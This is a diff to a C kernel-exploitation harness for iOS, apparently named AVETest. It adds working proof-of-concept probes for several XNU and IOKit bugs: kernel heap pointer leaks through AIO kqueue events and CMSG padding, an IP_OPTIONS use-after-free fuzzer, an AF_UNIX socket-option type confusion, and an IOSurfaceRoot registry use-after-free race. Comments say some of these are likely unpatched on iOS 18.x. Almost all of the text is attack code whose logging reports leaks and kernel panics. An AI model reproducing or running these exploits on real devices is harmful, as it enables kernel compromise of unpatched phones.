@@ -2263,10 +2263,14 @@ static void aio_kq_leak_probe(void)
     cb.aio_sigevent.sigev_signo = kq;
     cb.aio_sigevent.sigev_value.sival_ptr = (void *)0x4141414142424242ULL;
 
-    // submit aio_read on a thread - it blocks until we write to the fifo
+    // submit aio_read on a thread - it blocks until we write to the fifo.
+    // NOTE: fifo is non-seekable; aio may fail ESPIPE. Log errno and fall
+    // back to a regular file so the kevent still registers on the kqueue.
     __block int submitted = 0;
+    __block int suberr = 0;
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_DEFAULT, 0), ^{
         submitted = aio_read(&cb);
+        suberr = errno;
     });
 
     int hits = 0;
@@ -2276,15 +2280,55 @@ static void aio_kq_leak_probe(void)
         if (hits > 0 && i > 20) break;
     }
 
+    if (submitted != 0) {
+        // regular-file fallback: aio completes fast but the knote (and its
+        // kqext_sdata) stays registered in the kqueue after triggering.
+        char fpath[1024];
+        const char *tmp = getenv("TMPDIR");
+        if (tmp == NULL) tmp = "/tmp/";
+        snprintf(fpath, sizeof(fpath), "%saiofile.%d.%u", tmp, getpid(),
+                 arc4random());
+        int rfd = open(fpath, O_RDWR | O_CREAT | O_TRUNC, 0600);
+        if (rfd >= 0) {
+            if (ftruncate(rfd, 1 << 20) == 0) {
+                struct aiocb cb2;
+                memset(&cb2, 0, sizeof(cb2));
+                cb2.aio_fildes = rfd;
+                cb2.aio_buf = buf;
+                cb2.aio_nbytes = len;
+                cb2.aio_offset = 0;
+                cb2.aio_sigevent.sigev_notify = SIGEV_KEVENT;
+                cb2.aio_sigevent.sigev_signo = kq;
+                cb2.aio_sigevent.sigev_value.sival_ptr =
+                    (void *)0x4343434344444444ULL;
+                __block int sub2 = 0, err2 = 0;
+                dispatch_async(dispatch_get_global_queue(QOS_CLASS_DEFAULT, 0), ^{
+                    sub2 = aio_read(&cb2);
+                    err2 = errno;
+                });
+                for (int i = 0; i < 100; i++) {
+                    aio_kq_dump(kq, &hits);
+                    usleep(5000);
+                }
+                usleep(100000);
+                aio_kq_dump(kq, &hits);
+                sum_line("aiokq: file fallback submitted=%d err=%d", sub2, err2);
+            }
+            close(rfd);
+            unlink(fpath);
+        }
+    }
+
     char unblock[16];
     memset(unblock, 'Z', sizeof(unblock));
     write(wfd, unblock, sizeof(unblock));
     usleep(50000);
     aio_kq_dump(kq, &hits);
 
-    sum_line("aiokq: done hits=%d submitted=%d - kernel heap ptr leak %s",
-             hits, submitted, hits ? "GOT IT" : "none");
-    log_line("[i] aiokq: done hits=%d submitted=%d\n", hits, submitted);
+    sum_line("aiokq: done hits=%d submitted=%d err=%d - kernel heap ptr leak %s",
+             hits, submitted, suberr, hits ? "GOT IT" : "none");
+    log_line("[i] aiokq: done hits=%d submitted=%d err=%d\n",
+             hits, submitted, suberr);
 
     close(fd); close(wfd); close(kq);
     free(buf);
@@ -2304,6 +2348,9 @@ static void aio_kq_leak_probe(void)
 #define IPOPT_ITERS   60000
 
 static volatile int ipopt_stop;
+static volatile long ipopt_sock_ok, ipopt_sock_err;
+static volatile long ipopt_opt_ok, ipopt_opt_einval, ipopt_opt_err;
+static volatile long ipopt_send_ok, ipopt_send_err;
 
 static const uint8_t ipopt_sets[][64] = {
     {0x83,0x44,0x04, 127,0,0,1, 127,0,0,1, 127,0,0,1, 127,0,0,1,
@@ -2326,7 +2373,12 @@ static void *ipopt_worker(void *arg)
 {
     long tid = (long)arg;
     int s = socket(AF_INET, SOCK_DGRAM, 0);
-    if (s < 0) return NULL;
+    if (s < 0) {
+        __sync_fetch_and_add(&ipopt_sock_err, 1);
+        log_line("[i] ipopt: socket() failed errno=%d tid=%ld\n", errno, tid);
+        return NULL;
+    }
+    __sync_fetch_and_add(&ipopt_sock_ok, 1);
     int one = 1;
     setsockopt(s, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one));
 
@@ -2346,10 +2398,16 @@ static void *ipopt_worker(void *arg)
         if ((it & 0x3f) == 0) opt[2] = (uint8_t)(4 + (it % 40));
         if ((it & 0x7f) == 0)
             for (int k = 8; k < 40; k++) opt[k] = (uint8_t)(it * 31 + k);
-        socklen_t ol = (socklen_t)(8 + (it % 32));
-        setsockopt(s, IPPROTO_IP, IP_OPTIONS, opt, ol);
-        sendto(s, payload, sizeof(payload), 0,
-               (struct sockaddr *)&dst, sizeof(dst));
+        // ip_setoptions requires optlen % 4 == 0 and <= 40 - keep it valid
+        socklen_t ol = (socklen_t)(8 + 4 * (it % 8));
+        int sr = setsockopt(s, IPPROTO_IP, IP_OPTIONS, opt, ol);
+        if (sr == 0) __sync_fetch_and_add(&ipopt_opt_ok, 1);
+        else if (errno == EINVAL) __sync_fetch_and_add(&ipopt_opt_einval, 1);
+        else __sync_fetch_and_add(&ipopt_opt_err, 1);
+        ssize_t nr = sendto(s, payload, sizeof(payload), 0,
+                            (struct sockaddr *)&dst, sizeof(dst));
+        if (nr > 0) __sync_fetch_and_add(&ipopt_send_ok, 1);
+        else __sync_fetch_and_add(&ipopt_send_err, 1);
         if ((it & 0xff) == 0) {
             char rb[256];
             recv(s, rb, sizeof(rb), MSG_DONTWAIT);
@@ -2362,15 +2420,253 @@ static void *ipopt_worker(void *arg)
 static void ipopt_uaf_probe(void)
 {
     log_line("[i] ipopt: CVE-2026-43822 IP_OPTIONS UAF fuzz start\n");
+    ipopt_sock_ok = ipopt_sock_err = 0;
+    ipopt_opt_ok = ipopt_opt_einval = ipopt_opt_err = 0;
+    ipopt_send_ok = ipopt_send_err = 0;
     pthread_t th[IPOPT_THREADS];
-    for (long i = 0; i < IPOPT_THREADS; i++)
-        pthread_create(&th[i], NULL, ipopt_worker, (void *)i);
+    int created = 0;
+    for (long i = 0; i < IPOPT_THREADS; i++) {
+        th[i] = pthread_self();
+        if (pthread_create(&th[i], NULL, ipopt_worker, (void *)i) == 0)
+            created++;
+        else
+            log_line("[i] ipopt: pthread_create %ld failed errno=%d\n", i, errno);
+    }
     for (int i = 0; i < IPOPT_THREADS; i++)
         pthread_join(th[i], NULL);
     ipopt_stop = 0;
-    sum_line("ipopt: IP_OPTIONS UAF fuzz done %d threads x %d iters - PANIC=hit",
-             IPOPT_THREADS, IPOPT_ITERS);
+    sum_line("ipopt: IP_OPTIONS UAF fuzz done %d/%d threads x %d iters "
+             "sock=%ld/%ld opt_ok=%ld einval=%ld err=%ld send=%ld/%ld - PANIC=hit",
+             created, IPOPT_THREADS, IPOPT_ITERS,
+             ipopt_sock_ok, ipopt_sock_err,
+             ipopt_opt_ok, ipopt_opt_einval, ipopt_opt_err,
+             ipopt_send_ok, ipopt_send_err);
     log_line("[i] ipopt: done\n");
+}
+
+// ===== CVE-2026-43654: sbcreatecontrol CMSG padding kernel heap leak =====
+// sbcreatecontrol_mbuf copies CMSG_LEN(size) bytes but sets m_len to
+// CMSG_SPACE(size); the 1-3 alignment padding bytes are stale mbuf slab
+// data (zfree_nozero). IP_RECVTTL/IP_RECVTOS give 1-byte payloads ->
+// 3 padding bytes each per recvmsg. Unprivileged, loopback only.
+// Ported from apple-lol/CVE-2026-43654/poc.c (confirmed on iOS 26.3.1;
+// bug present in xnu <= 26.4, fixed 26.5 - need to verify 18.7.8).
+static void cmsg_leak_probe(void)
+{
+    log_line("[i] cmsg: CVE-2026-43654 sbcreatecontrol padding leak start\n");
+    int sock = socket(AF_INET, SOCK_DGRAM, 0);
+    if (sock < 0) { sum_line("cmsg: socket errno=%d", errno); return; }
+
+    int on = 1;
+    setsockopt(sock, IPPROTO_IP, IP_RECVTTL, &on, sizeof(on));
+    setsockopt(sock, IPPROTO_IP, 27 /* IP_RECVTOS */, &on, sizeof(on));
+
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sin_family = AF_INET;
+    sa.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+    sa.sin_port = htons(0);
+    if (bind(sock, (struct sockaddr *)&sa, sizeof(sa)) != 0) {
+        sum_line("cmsg: bind errno=%d", errno);
+        close(sock);
+        return;
+    }
+    socklen_t sl = sizeof(sa);
+    getsockname(sock, (struct sockaddr *)&sa, &sl);
+
+    int nz_rounds = 0, total_pad = 0;
+    char allpad[2048]; memset(allpad, 0, sizeof(allpad));
+    for (int round = 0; round < 40; round++) {
+        char payload = 'x';
+        sendto(sock, &payload, 1, 0, (struct sockaddr *)&sa, sizeof(sa));
+
+        unsigned char ctrl[1024];
+        char buf[64];
+        struct iovec iov = { buf, sizeof(buf) };
+        struct msghdr m;
+        memset(&m, 0, sizeof(m));
+        m.msg_iov = &iov; m.msg_iovlen = 1;
+        m.msg_control = ctrl; m.msg_controllen = sizeof(ctrl);
+
+        ssize_t n = recvmsg(sock, &m, 0);
+        if (n < 0) continue;
+
+        for (struct cmsghdr *cm = CMSG_FIRSTHDR(&m); cm;
+             cm = CMSG_NXTHDR(&m, cm)) {
+            if (cm->cmsg_level != IPPROTO_IP) continue;
+            if (cm->cmsg_type != IP_RECVTTL && cm->cmsg_type != 27) continue;
+            size_t data_len = cm->cmsg_len -
+                ((char *)CMSG_DATA(cm) - (char *)cm);
+            size_t pad = CMSG_SPACE(data_len) - cm->cmsg_len;
+            if (pad == 0 || pad > 8) continue;
+            unsigned char *ps = (unsigned char *)cm + cm->cmsg_len;
+            int nz = 0;
+            for (size_t i = 0; i < pad; i++) if (ps[i]) nz = 1;
+            total_pad += pad;
+            if (total_pad <= (int)sizeof(allpad))
+                memcpy(allpad + total_pad - pad, ps, pad);
+            if (nz) {
+                nz_rounds++;
+                char hx[64]; int o = 0;
+                for (size_t i = 0; i < pad && o < 60; i++)
+                    o += snprintf(hx + o, sizeof(hx) - o, "%02x", ps[i]);
+                log_line("[i] cmsg: r=%d type=%d pad=%zu bytes=%s\n",
+                         round, cm->cmsg_type, pad, hx);
+            }
+        }
+    }
+    close(sock);
+    // hexdump collected padding for offline analysis
+    char hx[4096]; int o = 0;
+    for (int i = 0; i < total_pad && i < 512 && o < 4000; i++)
+        o += snprintf(hx + o, sizeof(hx) - o, "%02x", (unsigned char)allpad[i]);
+    sum_line("cmsg: leak done rounds_nz=%d/40 total_pad=%d padhex=%s",
+             nz_rounds, total_pad, hx);
+    log_line("[i] cmsg: done\n");
+}
+
+// ===== CVE-2026-28972 (alt): SO_STATISTICS_EVENT type confusion =====
+// sosetopt() calls nstat_pcb_event(sotoinpcb(so)) with no domain check;
+// on AF_UNIX so_pcb is unpcb (200B) but inpcb.nstat_locus is at +0x230,
+// so the TAILQ walk derefs a pointer read past the allocation.
+// Confirmed panic on iOS 26.3.1 A19; unknown on 18.7.8 - worth one shot.
+static void so_stat_probe(void)
+{
+    log_line("[i] sostat: SO_STATISTICS_EVENT type confusion probe start\n");
+    int sv[2] = { -1, -1 };
+    if (socketpair(AF_UNIX, SOCK_STREAM, 0, sv) != 0) {
+        sum_line("sostat: socketpair errno=%d", errno);
+        return;
+    }
+    int64_t ev = 1; /* SO_STATISTICS_EVENT_ENTER_CELLFALLBACK */
+    int r = setsockopt(sv[0], SOL_SOCKET, 0x1123, &ev, sizeof(ev));
+    sum_line("sostat: setsockopt rc=%d errno=%d - PANIC=hit", r, errno);
+    log_line("[i] sostat: done rc=%d errno=%d\n", r, errno);
+    close(sv[0]); close(sv[1]);
+}
+
+// ===== CVE-2026-112477: IOSurfaceRootUserClient registry UAF =====
+// sel17 (async register) inserts a node holding surface->owner; if the
+// surface is freed while the node stays, registry walks deref stale owner.
+// Fixed only in iOS 26.7.2/27.2 - likely UNPATCHED on entire 18.x line.
+// Ported from sparticle62ops/israce-probe (Kimi-2011 research notes).
+// Calib first: sync sel17 must fail, async must succeed; else skip.
+#define IOSF_SEL_REG 17
+#define IOSF_SEL_DEREG 18
+
+static IOSurfaceRef iosf_mk_surface(void)
+{
+    int w = 64, h = 4, bpe = 4, pf = 0x42475241; /* 'BGRA' */
+    CFNumberRef W = CFNumberCreate(NULL, kCFNumberIntType, &w);
+    CFNumberRef H = CFNumberCreate(NULL, kCFNumberIntType, &h);
+    CFNumberRef B = CFNumberCreate(NULL, kCFNumberIntType, &bpe);
+    CFNumberRef P = CFNumberCreate(NULL, kCFNumberIntType, &pf);
+    const void *vk[4] = { CFSTR("IOSurfaceWidth"), CFSTR("IOSurfaceHeight"),
+                          CFSTR("IOSurfaceBytesPerElement"),
+                          CFSTR("IOSurfacePixelFormat") };
+    const void *vv[4] = { W, H, B, P };
+    CFDictionaryRef d = CFDictionaryCreate(NULL, vk, vv, 4,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    IOSurfaceRef s = IOSurfaceCreate(d);
+    CFRelease(d); CFRelease(W); CFRelease(H); CFRelease(B); CFRelease(P);
+    return s;
+}
+
+static kern_return_t iosf_reg_async(io_connect_t c, mach_port_t wp)
+{
+    uint64_t in[3] = { 1, 2, 3 };
+    uint64_t ref = 0x1122334455667788ull;
+    uint32_t soc = 0;
+    return IOConnectCallAsyncMethod(c, IOSF_SEL_REG, wp, &ref, 1,
+                                    NULL, 0, in, 24, NULL, &soc, NULL, NULL);
+}
+
+static kern_return_t iosf_reg_sync(io_connect_t c)
+{
+    uint64_t in[3] = { 1, 2, 3 };
+    return IOConnectCallMethod(c, IOSF_SEL_REG, NULL, 0, in, 24,
+                               NULL, NULL, NULL, NULL);
+}
+
+static volatile int iosf_run;
+static volatile uint64_t iosf_ops;
+static void *iosf_spam_lock(void *arg)
+{
+    IOSurfaceRef s = (IOSurfaceRef)arg;
+    uint32_t seed = 0;
+    while (iosf_run) {
+        IOSurfaceLock(s, 0, &seed);
+        IOSurfaceUnlock(s, 0, &seed);
+        __sync_fetch_and_add(&iosf_ops, 1);
+    }
+    return NULL;
+}
+
+static void iosf_uaf_probe(void)
+{
+    log_line("[i] iosf: CVE-2026-112477 IOSurfaceRoot registry UAF start\n");
+    io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                                                 IOServiceMatching("IOSurfaceRoot"));
+    if (!svc) { sum_line("iosf: IOSurfaceRoot not found"); return; }
+    io_connect_t c = MACH_PORT_NULL;
+    kern_return_t kr = IOServiceOpen(svc, mach_task_self(), 0, &c);
+    if (kr != KERN_SUCCESS || c == MACH_PORT_NULL) {
+        sum_line("iosf: open kr=0x%x", kr);
+        IOObjectRelease(svc);
+        return;
+    }
+
+    // calibrate: sync must fail (async-only method), async must succeed
+    mach_port_t wp = MACH_PORT_NULL;
+    mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &wp);
+    uint32_t rs = (uint32_t)iosf_reg_sync(c);
+    uint32_t ra = (uint32_t)iosf_reg_async(c, wp);
+    printf("[i] iosf: calib sync=0x%x async=0x%x\n", rs, ra);
+    sum_line("iosf: calib sync=0x%x async=0x%x", rs, ra);
+    if (ra != KERN_SUCCESS) {
+        sum_line("iosf: sel17 async unsupported on this build - dead end");
+        IOServiceClose(c);
+        mach_port_mod_refs(mach_task_self(), wp, MACH_PORT_RIGHT_RECEIVE, -1);
+        IOObjectRelease(svc);
+        return;
+    }
+    IOServiceClose(c);
+    mach_port_mod_refs(mach_task_self(), wp, MACH_PORT_RIGHT_RECEIVE, -1);
+
+    // lockdeg loop: register -> surface + lock/unlock threads -> close ->
+    // release. Published hit was iter ~100; run 300.
+    int done = 0;
+    for (int it = 0; it < 300; it++) {
+        io_connect_t cc = MACH_PORT_NULL;
+        if (IOServiceOpen(svc, mach_task_self(), 0, &cc)
+            != KERN_SUCCESS) break;
+        mach_port_t w = MACH_PORT_NULL;
+        mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &w);
+        if (iosf_reg_async(cc, w) != KERN_SUCCESS) {
+            IOServiceClose(cc);
+            mach_port_mod_refs(mach_task_self(), w, MACH_PORT_RIGHT_RECEIVE, -1);
+            continue;
+        }
+        IOSurfaceRef s = iosf_mk_surface();
+        if (!s) { IOServiceClose(cc); continue; }
+        iosf_run = 1; iosf_ops = 0;
+        pthread_t th[6];
+        for (int i = 0; i < 4; i++) pthread_create(&th[i], NULL, iosf_spam_lock, s);
+        usleep(100 + (it % 60) * 30);
+        IOServiceClose(cc);       // free point
+        usleep(300);
+        iosf_run = 0;
+        for (int i = 0; i < 4; i++) pthread_join(th[i], NULL);
+        CFRelease(s);              // walk point
+        mach_port_mod_refs(mach_task_self(), w, MACH_PORT_RIGHT_RECEIVE, -1);
+        done++;
+        if ((it % 50) == 49)
+            printf("[i] iosf: it=%d done=%d ops=%llu\n", it + 1, done,
+                   (unsigned long long)iosf_ops);
+    }
+    printf("[i] iosf: done iters=%d - PANIC=hit\n", done);
+    sum_line("iosf: registry UAF done iters=%d - PANIC=hit", done);
+    IOObjectRelease(svc);
 }
 
 // ===== CVE-2026-64747 AppleAVE2UserClient direct IOKit probe =====
@@ -3117,6 +3413,8 @@ static void ane_coreml_probe(void)
         // ave_recon dropped - VT clamps dims before kernel, 64747 unreachable via VT
         SWEEP_PHASE(iosurface_accel_recon); // 64760 IOSurfaceAccelerator kernel state leak
         SWEEP_PHASE(aio_kq_leak_probe);  // 84530 AIO kqueue kn_sdata kernel heap ptr leak
+        SWEEP_PHASE(cmsg_leak_probe);    // 43654 sbcreatecontrol CMSG padding heap leak
+        SWEEP_PHASE(iosf_uaf_probe);     // 112477 IOSurfaceRoot registry UAF - may panic
         SWEEP_PHASE(jpeg_uaf_probe);    // 43816 async+close UAF - BEFORE fuzz wedges queue
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
         SWEEP_PHASE(ipopt_uaf_probe);    // 43822 ip_input IP_OPTIONS UAF fuzz - may panic
@@ -3125,6 +3423,7 @@ static void ane_coreml_probe(void)
         SWEEP_PHASE(ane_coreml_probe);  // 43748 CoreML 254-input addchain (iOS18-safe path) - may panic
         SWEEP_PHASE(necp_uaf_probe);    // 43778 NECP flow_registration dual-free race
         SWEEP_PHASE(necp_race2_probe);  // 43778 v2: REMOVE_FLOW x8 vs REMOVE + same-client reclaim - LAST, may panic
+        SWEEP_PHASE(so_stat_probe);    // 28972 AF_UNIX SO_STATISTICS_EVENT type confusion - LAST, may panic
 #undef SWEEP_PHASE
         sum_line("=== SWEEP COMPLETE - kernel alive ===");
         printf("[i] AVETest: slim sweep finished\n");
